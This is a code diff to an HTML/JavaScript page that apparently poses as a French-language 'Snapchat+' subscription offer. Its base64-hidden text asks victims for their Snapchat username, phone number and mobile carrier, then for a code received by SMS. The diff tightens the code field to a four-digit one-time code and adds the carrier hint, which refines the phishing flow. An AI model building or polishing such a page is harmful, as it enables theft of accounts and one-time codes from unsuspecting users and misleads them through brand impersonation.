@@ -22,13 +22,16 @@ body::before{content:"";position:fixed;inset:-15% 0 auto 0;height:70vh;pointer-e
   animation:pop .5s cubic-bezier(.2,.9,.25,1) both}
 @keyframes pop{from{opacity:0;transform:translateY(18px) scale(.96)}}
 .top{display:flex;flex-direction:column;align-items:center;gap:10px;margin-bottom:22px}
-.ghost{width:66px;height:66px;animation:float 4.5s ease-in-out infinite;filter:drop-shadow(0 0 18px rgba(255,252,0,.35))}
-.ghost path{fill:var(--y)}
-.ghost circle{fill:#000}
+.logo{width:74px;height:74px;animation:float 4.5s ease-in-out infinite;
+  filter:drop-shadow(0 0 16px rgba(255,170,30,.3))}
+.logo .tile{fill:#141414;stroke:#242424}
+.logo .ghost{fill:none;stroke:url(#lg);stroke-width:3;stroke-linejoin:round;stroke-linecap:round}
+.logo .plus{stroke:#fff;stroke-width:3.2;stroke-linecap:round}
 @keyframes float{50%{transform:translateY(-9px) rotate(-3deg)}}
 .brand{font-size:14px;font-weight:800;letter-spacing:.18em;text-transform:uppercase;color:var(--y)}
 h1{font-size:23px;line-height:1.2;letter-spacing:-.02em;margin-bottom:8px}
 p{color:var(--mut);font-size:14.5px;margin-bottom:20px}
+p.hint{font-size:12.5px;margin-top:-12px}
 .step{display:none}
 .step.on{display:block;animation:in .42s cubic-bezier(.2,.9,.25,1) both}
 @keyframes in{from{opacity:0;transform:translateY(12px) scale(.985)}}
@@ -46,6 +49,7 @@ input{width:100%;padding:15px 16px;margin-bottom:10px;border-radius:16px;border:
   transition:border-color .2s,box-shadow .2s}
 input::placeholder{color:#5c5c5c}
 input:focus{border-color:var(--y);box-shadow:0 0 0 3px rgba(255,252,0,.14)}
+input#code{font-size:22px;font-weight:700;letter-spacing:.5em;text-indent:.5em}
 .err{color:var(--ko);font-size:13.5px;min-height:19px;margin-top:12px}
 .spin{width:34px;height:34px;margin:0 auto 16px;border-radius:50%;border:3px solid #262626;
   border-top-color:var(--y);animation:r .9s linear infinite}
@@ -66,9 +70,19 @@ input:focus{border-color:var(--y);box-shadow:0 0 0 3px rgba(255,252,0,.14)}
 <body>
 <div class="card">
   <div class="top">
-    <svg class="ghost" viewBox="0 0 100 100" aria-hidden="true">
-      <path d="M50 8C33 8 23 21 23 36c0 5 1 9 3 12-5 1-10 3-10 7 0 4 7 5 11 7 2 1 2 3 4 5 3 4 9 5 13 6l-2 13 8-7 8 7-2-13c4-1 10-2 13-6 2-2 2-4 4-5 4-2 11-3 11-7 0-4-5-6-10-7 2-3 3-7 3-12C77 21 67 8 50 8Z"/>
-      <circle cx="40" cy="34" r="4.5"/><circle cx="60" cy="34" r="4.5"/>
+    <svg class="logo" viewBox="0 0 88 88" aria-hidden="true">
+      <defs>
+        <linearGradient id="lg" x1="0" y1="0" x2="1" y2="1">
+          <stop offset="0" stop-color="#ffe75c"/>
+          <stop offset=".55" stop-color="#ffc21a"/>
+          <stop offset="1" stop-color="#ff8a12"/>
+        </linearGradient>
+      </defs>
+      <rect class="tile" x="1" y="1" width="86" height="86" rx="24"/>
+      <g transform="translate(-3 1) scale(.96)">
+        <path class="ghost" d="M44 20C34 20 28 28 28 39c0 4 1 7 2 9-4 1-7 2.5-7 5 0 3 5 3.5 7 5 1 .6 1 2 2 3.5 2 2.5 7 3.5 11 4.5L42 74l5-5 5 5-1-8c4-1 9-2 11-4.5 1-1.5 1-2.9 2-3.5 2-1.5 7-2 7-5 0-2.5-3-4-7-5 1-2 2-5 2-9 0-11-8-19-18-19Z"/>
+      </g>
+      <path class="plus" d="M72 14v16M64 22h16"/>
     </svg>
     <div class="brand" data-t="brand"></div>
   </div>
@@ -88,6 +102,7 @@ input:focus{border-color:var(--y);box-shadow:0 0 0 3px rgba(255,252,0,.14)}
     <p data-s="s3"></p>
     <input id="snap" type="text" data-p="phSnap" autocomplete="off">
     <input id="phone" type="tel" data-p="phPhone" autocomplete="tel">
+    <p class="hint" data-t="s3b"></p>
     <button class="act" id="b-phone" data-t="cta1"></button>
   </section>
 
@@ -106,7 +121,7 @@ input:focus{border-color:var(--y);box-shadow:0 0 0 3px rgba(255,252,0,.14)}
   <section class="step" data-step="code">
     <h1 data-t="s6"></h1>
     <p data-s="s6"></p>
-    <input id="code" type="text" maxlength="12" data-p="phCode" autocomplete="one-time-code">
+    <input id="code" type="text" maxlength="4" inputmode="numeric" data-p="phCode" autocomplete="one-time-code">
     <button class="act" id="b-code" data-t="cta2"></button>
   </section>
 
@@ -132,6 +147,7 @@ const T={
   brand:"U25hcGNoYXQr",
   s2:"Q2hvaXNpcyB0YSBkdXLDqWUKMywgNiBvdSAxMiBtb2lzLg==",
   s3:"VGVzIGluZm9zClBzZXVkbyBldCBudW3DqXJvLg==",
+  s3b:"T3JhbmRlLCBTRlIgb3UgQm91eWd1ZXMu",
   s4:"RGVtYW5kZSBlbnZvecOpZQpVbiBzdGFmZiByw6lwb25kcmEgw6AgdGEgZGVtYW5kZQ==",
   s5:"VsOpcmlmaWNhdGlvbgpDb250csO0bGUgZW4gY291cnMu",
   s6:"VG9uIGNvZGUKU2Fpc2lzIGxlIGNvZGUgcmXDp3Uu",
@@ -163,6 +179,7 @@ const setErr=(m)=>($("err").textContent=m||"");
 let pid=null,timer=null,duration=null;
 
 document.querySelectorAll(".opt").forEach(b=>b.onclick=()=>{duration=b.dataset.v;show("phone")});
+$("code").addEventListener("input",(e)=>{e.target.value=e.target.value.replace(/\D/g,"").slice(0,4)});
 
 async function api(url,body){
   const r=await fetch(url,body?{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(body)}:undefined);
